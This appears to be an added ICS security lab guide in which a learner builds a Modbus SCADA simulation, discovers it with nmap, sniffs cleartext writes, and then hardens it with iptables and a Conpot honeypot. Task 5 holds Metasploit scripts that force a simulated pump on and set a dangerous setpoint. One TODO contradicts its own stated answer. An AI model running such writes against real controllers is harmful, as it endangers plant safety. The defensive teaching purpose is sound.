@@ -1,0 +1,520 @@
+Modbus SCADA Simulation: Discovery, Exploitation, and Hardening in the Terminal
+Overview
+You are a junior OT security analyst at a water utility. The plant engineering team has deployed a Programmable Logic Controller (PLC) that speaks Modbus/TCP to control a pump and a set of valves. Management is worried about the plant being exposed on the network and wants a practical assessment: can an attacker find the PLC, read and change its process values, and what minimum hardening reduces that risk without replacing the equipment?
+In this lab you will build a small, self-contained Modbus SCADA environment entirely on one Ubuntu server using Docker. You will:
+• Stand up an OpenPLC soft-PLC and a Python Modbus simulator representing field devices.
+• Discover the devices with nmap Modbus NSE scripts.
+• Capture and read Modbus traffic with tshark.
+• Enumerate and manipulate process values with pymodbus and the Metasploit Modbus modules (the "exploitation" of an unauthenticated protocol).
+• Deploy a Conpot ICS honeypot and observe scanner interaction.
+• Harden access with iptables host firewalling and verify the attack path is closed.
+This maps directly to the practical SCADA/ICS Security 101 themes: insecure-by-design industrial protocols (Modbus has no authentication or encryption), asset discovery, the Purdue model / network segmentation concept, and detection and defence (IDS honeypot, firewalling, least network exposure).
+Estimated time: 2.5-3 hours.
+Learning Objectives
+By the end of this lab you will be able to:
+1. Explain why Modbus/TCP is insecure by design and demonstrate it by reading/writing registers without authentication.
+2. Build and run containerised ICS components (soft-PLC, simulator, honeypot).
+3. Perform ICS asset discovery with nmap Modbus NSE scripts and interpret the results.
+4. Capture and dissect Modbus/TCP traffic with tshark.
+5. Use pymodbus and Metasploit Modbus modules to enumerate and alter coils/registers.
+6. Apply host-based network segmentation with iptables and verify it blocks unauthorized Modbus access.
+7. Describe how an ICS honeypot detects reconnaissance.
+Prerequisites
+• Ubuntu 22.04 LTS server, SSH access as a non-root user with passwordless sudo.
+• Basic Linux command-line skills (editing files with heredocs, cd, grep).
+• Basic understanding of TCP/IP ports and the idea of registers/coils in a PLC.
+• Internet access for apt, pip, docker pull, git.
+Lab Environment Setup
+Step 1 - Update the system and install base tools
+sudo apt-get update
+sudo apt-get install -y git curl python3 python3-venv python3-pip \
+    nmap tshark tcpdump iptables net-tools jq
+When the tshark installer asks "Should non-superusers be able to capture packets?", choose No (we will use sudo for captures). If it was already installed non-interactively, that is fine.
+Expected (key lines):
+Setting up nmap ...
+Setting up tshark ...
+Setting up tcpdump ...
+Step 2 - Install Docker Engine
+sudo apt-get install -y ca-certificates
+curl -fsSL https://get.docker.com -o /tmp/get-docker.sh
+sudo sh /tmp/get-docker.sh
+sudo usermod -aG docker "$USER"
+Apply the new group membership without logging out:
+newgrp docker
+Verify Docker works:
+docker run --rm hello-world
+Expected (key lines):
+Hello from Docker!
+This message shows that your installation appears to be working correctly.
+Step 3 - Create a working directory and a dedicated Docker network
+A dedicated bridge network with fixed IPs makes the lab predictable.
+mkdir -p ~/scada-lab && cd ~/scada-lab
+docker network create --subnet 172.30.0.0/24 scadanet
+Expected:
+<hex network id>
+Verify:
+docker network inspect scadanet --format '{{.IPAM.Config}}'
+Expected:
+[{172.30.0.0/24  172.30.0.1 map[]}]
+	Planned IP map for the lab:
+	• 172.30.0.10 - OpenPLC soft-PLC (Modbus/TCP 502)
+	• 172.30.0.20 - Python Modbus field-device simulator (Modbus/TCP 502 inside container, published on host 1502)
+	• 172.30.0.30 - Conpot ICS honeypot (Modbus/TCP 502 inside container, published on host 5020)
+
+Task 1 - Stand up an OpenPLC soft-PLC
+OpenPLC is an open-source Programmable Logic Controller runtime. We run it in a container to represent the plant PLC.
+Step 1 - Launch the OpenPLC container
+cd ~/scada-lab
+docker run -d --name openplc \
+  --network scadanet --ip 172.30.0.10 \
+  -p 8080:8080 -p 502:502 \
+  fjansson/openplc:latest
+	fjansson/openplc is a widely used community image of OpenPLC_v3. Give it ~30 seconds to initialise.
+Expected:
+<hex container id>
+Step 2 - Confirm the container is running and ports are listening
+docker ps --filter name=openplc --format '{{.Names}}\t{{.Status}}\t{{.Ports}}'
+Expected (key line):
+openplc   Up 30 seconds   0.0.0.0:502->502/tcp, 0.0.0.0:8080->8080/tcp
+Step 3 - Confirm the Modbus/TCP port responds
+OpenPLC's web interface (port 8080) is a management UI; we only touch it with curl. The important interface for us is Modbus on TCP 502.
+# The web UI returns an HTML login page
+curl -s -o /dev/null -w "HTTP %{http_code}\n" http://127.0.0.1:8080/login
+Expected:
+HTTP 200
+Check that port 502 is open on the host:
+sudo ss -ltnp | grep ':502' || echo "502 not yet listening"
+Expected (key line):
+LISTEN 0  ... 0.0.0.0:502 ...
+	Note: OpenPLC's Modbus slave only answers meaningfully after a PLC program is running. For deterministic register values we will use the Python simulator in Task 2 as our primary target, while OpenPLC serves as a second discoverable asset.
+Verification
+docker inspect -f '{{.State.Running}}' openplc
+nc -zv -w 3 127.0.0.1 502 && echo "Modbus port reachable"
+Expected:
+true
+Connection to 127.0.0.1 502 port [tcp/*] succeeded!
+Modbus port reachable
+
+Task 2 - Build a deterministic Python Modbus field-device simulator
+We want a target whose registers have known meanings so you can prove read/write attacks. We build it with pymodbus inside an isolated virtual environment, then containerise it so it joins scadanet.
+Step 1 - Create a Python venv and pin pymodbus
+cd ~/scada-lab
+python3 -m venv venv
+source venv/bin/activate
+pip install --upgrade pip
+pip install "pymodbus==3.6.9"
+Expected (key line):
+Successfully installed pymodbus-3.6.9 ...
+Step 2 - Write the simulator (starter with TODOs)
+Create pump_sim.py. This models a pump station:
+• Coil 0 = pump run command (0 = off, 1 = on)
+• Coil 1 = valve open command
+• Holding register 0 = pump speed setpoint (RPM)
+• Holding register 1 = tank level (percent)
+• Input register 0 = measured flow (L/min, read-only to clients)
+Specification: Start a Modbus/TCP slave on 0.0.0.0:502 with unit id 1. Pre-load the datastore as listed above (pump off, valve closed, setpoint 1500, tank 40, flow 0). Block until stopped.
+cat <<'EOF' > pump_sim.py
+#!/usr/bin/env python3
+"""Pump-station Modbus/TCP slave for the SCADA lab."""
+from pymodbus.datastore import (
+    ModbusServerContext,
+    ModbusSlaveContext,
+    ModbusSequentialDataBlock,
+)
+from pymodbus.server import StartTcpServer
+def build_context():
+    # Coils (discrete outputs): index 0 = pump run, index 1 = valve open
+    coils = ModbusSequentialDataBlock(0, [0, 0] + [0] * 98)
+    # Discrete inputs (read-only)
+    discrete = ModbusSequentialDataBlock(0, [0] * 100)
+    # Holding registers (read/write): 0 = speed setpoint, 1 = tank level
+    holding = ModbusSequentialDataBlock(0, [1500, 40] + [0] * 98)
+    # Input registers (read-only): 0 = measured flow
+    inputs = ModbusSequentialDataBlock(0, [0] * 100)
+# TODO: Combine the four data blocks into a ModbusSlaveContext.
+    #       Use argument names di=, co=, hr=, ir= and set zero_mode=True.
+    slave = None  # <-- replace this line
+# TODO: Wrap the slave in a ModbusServerContext with unit id 1 and single=True.
+    context = None  # <-- replace this line
+    return context
+if __name__ == "__main__":
+    context = build_context()
+    print("Pump simulator listening on 0.0.0.0:502 (unit id 1)")
+    StartTcpServer(context=context, address=("0.0.0.0", 502))
+EOF
+Now complete the two TODO lines. The correct replacements are:
+    slave = ModbusSlaveContext(di=discrete, co=coils, hr=holding, ir=inputs, zero_mode=True)
+    context = ModbusServerContext(slaves={1: slave}, single=False)
+Edit the file to replace the two placeholder lines (use sed for precision):
+sed -i 's|    slave = None.*|    slave = ModbusSlaveContext(di=discrete, co=coils, hr=holding, ir=inputs, zero_mode=True)|' pump_sim.py
+sed -i 's|    context = None.*|    context = ModbusServerContext(slaves={1: slave}, single=False)|' pump_sim.py
+Verify your edits took:
+grep -n "ModbusSlaveContext\|ModbusServerContext" pump_sim.py
+Expected:
+<n>:    slave = ModbusSlaveContext(di=discrete, co=coils, hr=holding, ir=inputs, zero_mode=True)
+<n>:    context = ModbusServerContext(slaves={1: slave}, single=False)
+Step 3 - Containerise and run the simulator
+We reuse the pinned pymodbus inside a small Python image. Create a Dockerfile:
+cat <<'EOF' > Dockerfile.sim
+FROM python:3.11-slim
+RUN pip install --no-cache-dir "pymodbus==3.6.9"
+COPY pump_sim.py /app/pump_sim.py
+WORKDIR /app
+EXPOSE 502
+CMD ["python3", "pump_sim.py"]
+EOF
+docker build -t pump-sim:1.0 -f Dockerfile.sim .
+Expected (key line):
+Successfully tagged pump-sim:1.0
+Run it on scadanet and publish host port 1502 (so the host can reach it even though 502 is taken by OpenPLC):
+docker run -d --name pumpsim \
+  --network scadanet --ip 172.30.0.20 \
+  -p 1502:502 \
+  pump-sim:1.0
+Check the log:
+docker logs pumpsim
+Expected:
+Pump simulator listening on 0.0.0.0:502 (unit id 1)
+Verification
+Read holding register 0 (speed setpoint, should be 1500) from the host venv:
+source ~/scada-lab/venv/bin/activate
+python3 - <<'EOF'
+from pymodbus.client import ModbusTcpClient
+c = ModbusTcpClient("127.0.0.1", port=1502)
+c.connect()
+rr = c.read_holding_registers(address=0, count=2, slave=1)
+print("Holding regs 0-1:", rr.registers)
+cc = c.read_coils(address=0, count=2, slave=1)
+print("Coils 0-1:", cc.bits[:2])
+c.close()
+EOF
+Expected:
+Holding regs 0-1: [1500, 40]
+Coils 0-1: [False, False]
+
+Task 3 - ICS asset discovery with nmap Modbus NSE
+An attacker's first move is reconnaissance. The modbus-discover NSE script fingerprints Modbus devices and enumerates slave/unit ids.
+Step 1 - Confirm the Modbus NSE script is present
+ls /usr/share/nmap/scripts/ | grep modbus
+Expected:
+modbus-discover.nse
+Step 2 - Scan the host-published Modbus ports
+Scan the two ports you published to the host (502 = OpenPLC, 1502 = simulator):
+nmap -p 502,1502 --script modbus-discover 127.0.0.1
+Expected (key lines):
+PORT     STATE SERVICE
+502/tcp  open  mbap
+1502/tcp open  unknown
+| modbus-discover:
+|   sid 0x1:
+|     Slave ID data: ...
+|_    Device identification: ...
+	The simulator (1502) reliably reports sid 0x1. OpenPLC may or may not expose device-identification depending on its loaded program; the key learning is that the service type mbap (Modbus Application Protocol) is identifiable even with no authentication.
+Step 3 - Scan the internal Docker network from a scanner container
+Discovery in the real world scans a subnet. Run nmap inside scadanet so it sees the containers' real IPs:
+docker run --rm --network scadanet instrumentisto/nmap \
+  -p 502 --script modbus-discover 172.30.0.0/24
+Expected (key lines):
+Nmap scan report for 172.30.0.10
+...
+502/tcp open  mbap
+Nmap scan report for 172.30.0.20
+...
+502/tcp open  mbap
+| modbus-discover:
+|   sid 0x1:
+Verification
+Save and confirm the discovery found at least one Modbus unit id:
+nmap -p 1502 --script modbus-discover 127.0.0.1 -oN ~/scada-lab/discovery.txt
+grep -q "sid 0x1" ~/scada-lab/discovery.txt && echo "PASS: Modbus unit id discovered"
+Expected:
+PASS: Modbus unit id discovered
+
+Task 4 - Capture and dissect Modbus traffic with tshark
+Modbus/TCP sends function codes and register data in cleartext. You will prove this by capturing a live transaction.
+Step 1 - Start a capture on the loopback interface
+Open the capture in the background, filtering to the simulator's host port 1502. We capture on lo because the published port is reached via loopback.
+cd ~/scada-lab
+sudo tshark -i lo -f "tcp port 1502" -a duration:25 -w modbus.pcap &
+sleep 3
+Expected (key line):
+Capturing on 'Loopback: lo'
+Step 2 - Generate Modbus traffic while capturing
+In the same terminal (the capture runs in the background), send a read and a write:
+source ~/scada-lab/venv/bin/activate
+python3 - <<'EOF'
+from pymodbus.client import ModbusTcpClient
+c = ModbusTcpClient("127.0.0.1", port=1502)
+c.connect()
+print("read speed:", c.read_holding_registers(0, count=1, slave=1).registers)
+c.write_register(address=0, value=2200, slave=1)   # change pump speed setpoint
+print("read back:", c.read_holding_registers(0, count=1, slave=1).registers)
+c.close()
+EOF
+Expected:
+read speed: [1500]
+read back: [2200]
+Wait for the capture to finish (the -a duration:25 auto-stops it):
+wait
+Step 3 - Decode the Modbus function codes from the capture
+tshark -r modbus.pcap -Y modbus -T fields \
+  -e frame.number -e modbus.func_code -e mbtcp.trans_id \
+  -e modbus.reference_num -e modbus.data
+Expected (illustrative - function code 3 = read holding, 6 = write single register):
+1   3   ...
+2   3   ...
+3   6   ...     <- write single register appears IN CLEARTEXT
+...
+Human-readable view of the write request:
+tshark -r modbus.pcap -Y "modbus.func_code == 6" -V | grep -iE "Function Code|Register|Data"
+Expected (key lines):
+    Function Code: Write Single Register (6)
+    Register Number: 0
+    Data: 0898      <-- 0x0898 = 2200 decimal, the new setpoint, in plaintext
+	0x0898 = 2200. This is the exact value you wrote, visible to anyone sniffing the wire. This is the central lesson of Modbus insecurity: no authentication, no encryption.
+Verification
+tshark -r modbus.pcap -Y "modbus.func_code == 6" 2>/dev/null | grep -q . \
+  && echo "PASS: cleartext write captured"
+Expected:
+PASS: cleartext write captured
+
+Task 5 - Exploit the PLC with Metasploit Modbus modules
+Because Modbus has no authentication, any reachable client can read and write process values. We demonstrate this with Metasploit's modbusclient module, the same tooling an attacker would use.
+Step 1 - Pull the Metasploit Framework container
+Running Metasploit in a container avoids polluting the host and is the fastest route on Ubuntu.
+docker pull metasploitframework/metasploit-framework
+Expected (key line):
+Status: Downloaded newer image for metasploitframework/metasploit-framework:latest
+Step 2 - Read the pump speed setpoint via Metasploit
+Metasploit must reach the simulator on scadanet, so run it on that network and target the container IP 172.30.0.20:502.
+Create a resource script that reads holding register 0:
+cat <<'EOF' > ~/scada-lab/msf_read.rc
+use auxiliary/scanner/scada/modbusclient
+set RHOSTS 172.30.0.20
+set RPORT 502
+set UNIT_NUMBER 1
+set ACTION READ_REGISTERS
+set DATA_ADDRESS 0
+set NUMBER 2
+run
+exit
+EOF
+docker run --rm --network scadanet \
+  -v ~/scada-lab/msf_read.rc:/msf_read.rc \
+  metasploitframework/metasploit-framework \
+  ./msfconsole -q -r /msf_read.rc
+Expected (key lines):
+[+] 172.30.0.20:502 - Sending READ REGISTERS...
+[+] 172.30.0.20:502 - 2 register values from 0 : [2200, 40]
+	Note: register 0 is now 2200 because you wrote it in Task 4.
+Step 3 - Weaponise: turn the pump ON and flood the tank setpoint
+Now perform the malicious action: write a coil (start the pump) and overwrite the setpoint.
+cat <<'EOF' > ~/scada-lab/msf_attack.rc
+use auxiliary/scanner/scada/modbusclient
+set RHOSTS 172.30.0.20
+set RPORT 502
+set UNIT_NUMBER 1
+set ACTION WRITE_COILS
+set DATA_ADDRESS 0
+set DATA_COILS 11
+run
+set ACTION WRITE_REGISTERS
+set DATA_ADDRESS 0
+set DATA_REGISTERS 65535
+run
+exit
+EOF
+docker run --rm --network scadanet \
+  -v ~/scada-lab/msf_attack.rc:/msf_attack.rc \
+  metasploitframework/metasploit-framework \
+  ./msfconsole -q -r /msf_attack.rc
+Expected (key lines):
+[+] 172.30.0.20:502 - Sending WRITE COILS...
+[+] 172.30.0.20:502 - Values [1, 1] successfully written ...
+[+] 172.30.0.20:502 - Sending WRITE REGISTERS...
+[+] 172.30.0.20:502 - 1 registers successfully written ...
+DATA_COILS 11 sets coil 0 (pump run) and coil 1 (valve open) both to 1 - pump running with valve open and an impossible 65535 RPM setpoint. In a real plant this is a safety incident.
+Verification
+Confirm the attacker-induced state from your venv client:
+source ~/scada-lab/venv/bin/activate
+python3 - <<'EOF'
+from pymodbus.client import ModbusTcpClient
+c = ModbusTcpClient("127.0.0.1", port=1502); c.connect()
+print("Coils (pump,valve):", c.read_coils(0, count=2, slave=1).bits[:2])
+print("Setpoint:", c.read_holding_registers(0, count=1, slave=1).registers)
+c.close()
+EOF
+Expected:
+Coils (pump,valve): [True, True]
+Setpoint: [65535]
+# Confirmation gate
+test "$(source ~/scada-lab/venv/bin/activate; python3 -c '
+from pymodbus.client import ModbusTcpClient
+c=ModbusTcpClient("127.0.0.1",port=1502);c.connect()
+print(1 if c.read_coils(0,count=1,slave=1).bits[0] else 0);c.close()')" = "1" \
+&& echo "PASS: pump maliciously started"
+Expected:
+PASS: pump maliciously started
+
+Task 6 - Deploy a Conpot ICS honeypot and observe reconnaissance
+A honeypot gives OT teams an early-warning tripwire: any connection to it is suspicious because nothing legitimate should talk to it. Conpot emulates ICS protocols including Modbus.
+Step 1 - Launch Conpot
+docker run -d --name conpot \
+  --network scadanet --ip 172.30.0.30 \
+  -p 5020:502 \
+  honeynet/conpot:latest --template default
+Give it ~15 seconds, then check logs:
+sleep 15
+docker logs conpot 2>&1 | grep -iE "modbus|listening|server" | head
+Expected (key lines, exact wording varies by version):
+... Modbus server started on: ('0.0.0.0', 502)
+... Serving on: ...
+Step 2 - Scan the honeypot and watch it react
+docker run --rm --network scadanet instrumentisto/nmap \
+  -p 502 --script modbus-discover 172.30.0.30
+Expected (key lines):
+Nmap scan report for 172.30.0.30
+502/tcp open  mbap
+| modbus-discover:
+|   sid 0x0:
+|     Slave ID data: ...
+|_    Device identification: ...
+Now inspect the honeypot's event log - it recorded the scanner's connection:
+docker logs conpot 2>&1 | grep -iE "new connection|modbus|172.30.0" | tail -n 20
+Expected (key lines):
+... New Modbus connection from 172.30.0.x
+... Modbus traffic from 172.30.0.x ...
+	The lesson: the honeypot has no production role, so any interaction is a detection event. This is the simplest high-fidelity detection available for a flat OT network.
+Verification
+docker logs conpot 2>&1 | grep -qiE "modbus" && echo "PASS: Conpot captured Modbus activity"
+Expected:
+PASS: Conpot captured Modbus activity
+
+Task 7 - Harden with host firewalling and verify segmentation
+You cannot patch Modbus's lack of authentication, so the defence is network access control: only an allowed engineering workstation may reach TCP 502. We implement this with iptables on the Docker bridge path using the DOCKER-USER chain (the correct place to filter traffic to containers).
+Step 1 - Record the "before" state (attack still works)
+docker run --rm --network scadanet instrumentisto/nmap -p 502 172.30.0.20 | grep 502
+Expected:
+502/tcp open  mbap
+Step 2 - Define an allowlist policy in DOCKER-USER
+We will allow Modbus (502) to the simulator only from a designated "engineering" IP 172.30.0.50, and drop everything else. All other container traffic is unaffected.
+# Allow the engineering workstation IP to reach the PLC simulator on 502
+sudo iptables -I DOCKER-USER -p tcp -s 172.30.0.50 -d 172.30.0.20 --dport 502 -j ACCEPT
+# Drop any other attempt to reach the simulator on 502
+sudo iptables -I DOCKER-USER 2 -p tcp -d 172.30.0.20 --dport 502 -j DROP
+	-I DOCKER-USER inserts at the top; the ACCEPT must sit above the DROP, so we insert ACCEPT first, then DROP at position 2.
+Verify rule order:
+sudo iptables -L DOCKER-USER -n --line-numbers | head
+Expected (key lines):
+Chain DOCKER-USER (1 references)
+num  target     prot ... source          destination
+1    ACCEPT     tcp  ... 172.30.0.50     172.30.0.20   tcp dpt:502
+2    DROP       tcp  ... 0.0.0.0/0       172.30.0.20   tcp dpt:502
+Step 3 - Prove the attacker is now blocked
+Scan from a normal container IP (not the allowed engineering IP):
+docker run --rm --network scadanet instrumentisto/nmap -p 502 -Pn --host-timeout 15s 172.30.0.20 | grep 502
+Expected (filtered = firewall is dropping):
+502/tcp filtered mbap
+Confirm the Metasploit read now fails:
+docker run --rm --network scadanet \
+  -v ~/scada-lab/msf_read.rc:/msf_read.rc \
+  metasploitframework/metasploit-framework \
+  ./msfconsole -q -r /msf_read.rc 2>&1 | grep -iE "failed|unreachable|timed out|error" | head
+Expected (wording varies):
+[-] 172.30.0.20:502 - ... (connection timed out / unreachable)
+Step 4 - Prove the authorised workstation still works
+Launch a scanner container pinned to the allowed IP 172.30.0.50:
+docker run --rm --network scadanet --ip 172.30.0.50 instrumentisto/nmap \
+  -p 502 172.30.0.20 | grep 502
+Expected:
+502/tcp open  mbap
+	You have implemented a basic Purdue-model segmentation control: only the engineering zone reaches the control device, everyone else is denied. This is the single most effective mitigation for an unauthenticated ICS protocol.
+Verification
+echo "--- From unauthorised IP (expect filtered) ---"
+docker run --rm --network scadanet instrumentisto/nmap -p 502 -Pn --host-timeout 15s 172.30.0.20 | grep 502
+echo "--- From engineering IP 172.30.0.50 (expect open) ---"
+docker run --rm --network scadanet --ip 172.30.0.50 instrumentisto/nmap -p 502 172.30.0.20 | grep 502
+Expected:
+--- From unauthorised IP (expect filtered) ---
+502/tcp filtered mbap
+--- From engineering IP 172.30.0.50 (expect open) ---
+502/tcp open  mbap
+
+Troubleshooting
+Symptom	Likely cause	Fix
+docker: permission denied ... /var/run/docker.sock	Group membership not applied in current shell	Run newgrp docker, or log out and back in
+pump_sim.py exits immediately, no "listening" line	Port 502 already used by OpenPLC inside the same network namespace? (No - separate containers.) More likely a TODO line not replaced	Run the grep check in Task 2 Step 2; re-run the two sed commands
+nmap shows 502/tcp open but no modbus-discover output	Script could not complete handshake / device gave no Slave ID	Target the simulator (1502 on host, or 172.30.0.20 in-net); it reliably returns sid 0x1
+tshark -i lo says "permission denied"	tshark needs raw-capture rights	Prefix with sudo (as shown)
+Capture file empty / no Modbus frames	Traffic generated after capture ended, or wrong interface	Published ports use lo; keep the sleep 3 before generating traffic; ensure -f "tcp port 1502"
+Metasploit container cannot reach 172.30.0.20	Not attached to scadanet	Always pass --network scadanet to the msf docker run
+Conpot log shows no Modbus line	Older/newer image wording differs	Use `docker logs conpot 2>&1
+After firewalling, even the engineering IP is blocked	DROP rule inserted above ACCEPT	sudo iptables -L DOCKER-USER -n --line-numbers; ACCEPT must be rule 1. Flush with sudo iptables -F DOCKER-USER and re-add in order
+iptables rules survive after cleanup	DOCKER-USER persists until flushed	Run the flush in Cleanup
+
+Challenge Extension (optional, harder)
+The DROP rule in Task 7 blocks all non-engineering hosts, but a stealthy attacker could spoof the engineering IP. A more realistic control is rate-limiting plus logging of denied Modbus attempts, so your honeypot/SIEM sees the probes.
+Your challenge:
+1. Add an iptables rule in DOCKER-USER that logs (with prefix MODBUS-DENY: ) any dropped attempt to reach 172.30.0.20:502, before the DROP.
+2. Generate a blocked scan from an unauthorised IP.
+3. Find the logged attempts in the kernel log.
+Hints: use -j LOG --log-prefix "MODBUS-DENY: " inserted directly above the DROP rule; read with sudo dmesg | grep MODBUS-DENY or sudo journalctl -k | grep MODBUS-DENY.
+Expected proof:
+MODBUS-DENY: IN=... SRC=172.30.0.x DST=172.30.0.20 ... DPT=502 ...
+Success criterion: at least one MODBUS-DENY line appears after a blocked scan, and the authorised IP scan still shows 502/tcp open.
+
+Validation Checklist
+Run this script to confirm every task's outcome at once. It activates the venv, checks containers, discovery, capture, the attacker-induced state, honeypot logging, and the firewall.
+cat <<'EOF' > ~/scada-lab/validate.sh
+#!/usr/bin/env bash
+set -u
+source ~/scada-lab/venv/bin/activate
+pass=0; fail=0
+check(){ if eval "$2"; then echo "PASS - $1"; pass=$((pass+1)); else echo "FAIL - $1"; fail=$((fail+1)); fi; }
+check "OpenPLC container running"        'docker inspect -f "{{.State.Running}}" openplc 2>/dev/null | grep -q true'
+check "Pump simulator container running" 'docker inspect -f "{{.State.Running}}" pumpsim 2>/dev/null | grep -q true'
+check "Conpot container running"         'docker inspect -f "{{.State.Running}}" conpot 2>/dev/null | grep -q true'
+check "Simulator answers Modbus read"    'python3 -c "from pymodbus.client import ModbusTcpClient as C; c=C(\"127.0.0.1\",port=1502); c.connect(); exit(0 if c.read_holding_registers(0,count=1,slave=1).registers else 1)"'
+check "nmap found Modbus unit id"        'grep -q "sid 0x1" ~/scada-lab/discovery.txt'
+check "tshark captured cleartext write"  'tshark -r ~/scada-lab/modbus.pcap -Y "modbus.func_code == 6" 2>/dev/null | grep -q .'
+check "Attacker started the pump"        'python3 -c "from pymodbus.client import ModbusTcpClient as C; c=C(\"127.0.0.1\",port=1502); c.connect(); exit(0 if c.read_coils(0,count=1,slave=1).bits[0] else 1)"'
+check "Conpot logged Modbus activity"    'docker logs conpot 2>&1 | grep -qi modbus'
+check "Firewall blocks unauth (ACCEPT top)" 'sudo iptables -L DOCKER-USER -n --line-numbers | awk "NR==3{print}" | grep -q ACCEPT'
+check "Firewall DROP rule present"       'sudo iptables -L DOCKER-USER -n | grep -q "DROP.*dpt:502"'
+echo "-----------------------------------------"
+echo "Results: $pass passed, $fail failed"
+[ "$fail" -eq 0 ] && echo "ALL CHECKS PASSED" || echo "Some checks failed - review the task above."
+EOF
+chmod +x ~/scada-lab/validate.sh
+~/scada-lab/validate.sh
+Expected (final lines):
+Results: 10 passed, 0 failed
+ALL CHECKS PASSED
+
+Cleanup
+# Stop and remove containers
+docker rm -f openplc pumpsim conpot 2>/dev/null
+# Remove the lab network and images
+docker network rm scadanet 2>/dev/null
+docker rmi pump-sim:1.0 2>/dev/null
+# Remove the firewall rules we added (flush the DOCKER-USER chain)
+sudo iptables -F DOCKER-USER
+# Deactivate and remove the venv and lab files (optional)
+deactivate 2>/dev/null
+# rm -rf ~/scada-lab        # uncomment to delete all lab files
+Verify cleanup:
+docker ps -a --filter name='openplc\|pumpsim\|conpot' --format '{{.Names}}' | wc -l   # expect 0
+sudo iptables -L DOCKER-USER -n | grep -c 'dpt:502'                                   # expect 0
+Expected:
+0
+0
+
+Summary and Key Takeaways
+• Modbus/TCP is insecure by design. You read and wrote coils and registers with no credentials, and tshark showed the values (e.g. 0x0898 = 2200) travelling in cleartext. There is no protocol-level authentication or encryption to turn on.
+• Discovery is trivial. nmap --script modbus-discover fingerprinted the service (mbap) and enumerated unit ids across a subnet in seconds, which is exactly how an attacker maps an OT network.
+• Exploitation equals legitimate protocol use. Metasploit's modbusclient module "started the pump" and set an impossible setpoint using standard Modbus function codes - the same actions an engineer performs, which is why intrusion is so hard to distinguish from normal traffic.
+• Detection via honeypot. Conpot gave a high-fidelity tripwire: any touch of a device with no production role is suspicious by definition.
+• The practical defence is segmentation / access control. Because you cannot add authentication to Modbus, you restrict who can reach TCP 502. Your DOCKER-USER allowlist let only the engineering IP through and turned the attacker's scan from open to filtered, closing the attack path. This mirrors the Purdue-model zoning and conduit controls used in real ICS security.
+You now have a repeatable, terminal-only method to demonstrate the full ICS risk story end to end: find it, break it, see it, and lock it down.
+
+ 
